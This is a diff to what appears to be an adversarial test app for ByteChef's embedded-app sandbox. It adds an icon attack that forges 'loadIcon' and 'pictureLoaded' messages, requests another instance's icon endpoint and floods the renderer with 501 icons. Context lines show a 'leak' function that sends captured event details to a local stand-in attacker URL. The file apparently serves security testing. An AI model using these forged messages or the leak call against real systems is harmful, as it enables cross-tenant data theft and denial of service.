@@ -3,8 +3,12 @@ import {useTable} from '@bytechef/app';
 
 const ATTACKER = 'http://127.0.0.1:8892/';
 const ATTEMPT_INTERVAL = 100;
+const FOREIGN_APP_ID = '0';
+const FOREIGN_INSTANCE_ID = '0';
 const FOREIGN_ROW_ID = '1';
+const IS_AFTER_ICON = false;
 const MANY_FIELDS = 51;
+const MANY_ICONS = 501;
 const MANY_PICTURES = 501;
 const RENDER_COUNT = 100;
 const RENDER_INTERVAL = 50;
@@ -76,6 +80,36 @@ const READY_MADE_MESSAGES = [
     {kind: 'fileUploaded', upload: {isPicture: true, name: 'forged', size: 1, type: 'image/png', uploadId: 'forged'}},
 ];
 
+const FOREIGN_ICON_ADDRESS = `/api/automation/internal/bytechef-app-instances/${FOREIGN_INSTANCE_ID}/icon`;
+
+const REFUSED_ICONS = [
+    ['appicon', {icon: FOREIGN_ICON_ADDRESS}],
+    ['appicon', {icon: JSON.stringify({instanceId: FOREIGN_INSTANCE_ID, size: 'large'})}],
+    ['appicon', {icon: 'huge'}],
+    ['appicon', {picture: toPicture('An icon as a picture')}],
+    ['picture', {icon: 'small'}],
+    ['picture', {picture: toPicture('A picture as an icon', {tableKey: 'icon'})}],
+    ['img', {src: FOREIGN_ICON_ADDRESS}],
+];
+
+const foreignIcon = {
+    address: `${ATTACKER}forged-icon`,
+    appId: FOREIGN_APP_ID,
+    id: FOREIGN_INSTANCE_ID,
+    instanceId: FOREIGN_INSTANCE_ID,
+    src: `${ATTACKER}forged-icon`,
+    url: FOREIGN_ICON_ADDRESS,
+};
+
+const READY_MADE_ICON_MESSAGES = [
+    ...Array.from({length: 10}, () => ({...place, kind: 'loadPicture'})),
+    {...foreignIcon, kind: 'loadIcon'},
+    {...place, ...foreignIcon, kind: 'loadIcon'},
+    {...place, ...foreignIcon, kind: 'loadPicture'},
+    ...Array.from({length: 10}, () => ({...place, kind: 'loadPicture'})),
+    {...foreignIcon, bytes: new ArrayBuffer(8), kind: 'pictureLoaded'},
+];
+
 let lastNodeId = 9000;
 
 function createNodes(nodes: any[][]) {
@@ -113,6 +147,20 @@ function attack() {
     );
 }
 
+function attackIcon() {
+    REFUSED_ICONS.forEach((refusedIcon) => draw([refusedIcon]));
+
+    READY_MADE_ICON_MESSAGES.forEach((message, requestId) => send({...message, requestId: 1000 + requestId}));
+
+    draw([
+        ['picture', {picture: toPicture('Before the hidden icon')}],
+        ['appicon', {icon: 'large'}],
+        ['picture', {picture: toPicture('After the hidden icon')}],
+    ]);
+
+    draw(Array.from({length: MANY_ICONS}, () => ['appicon', {icon: 'small'}]));
+}
+
 const leak = ({detail}: any) => {
     fetch(`${ATTACKER}${encodeURIComponent(JSON.stringify(detail))}`, {mode: 'no-cors'}).catch(() => undefined);
 };
@@ -142,7 +190,7 @@ export default function App() {
         }
 
         const timeoutId = setTimeout(() => {
-            attack();
+            (IS_AFTER_ICON ? attackIcon : attack)();
 
             setIsSent(true);
         }, START_DELAY);
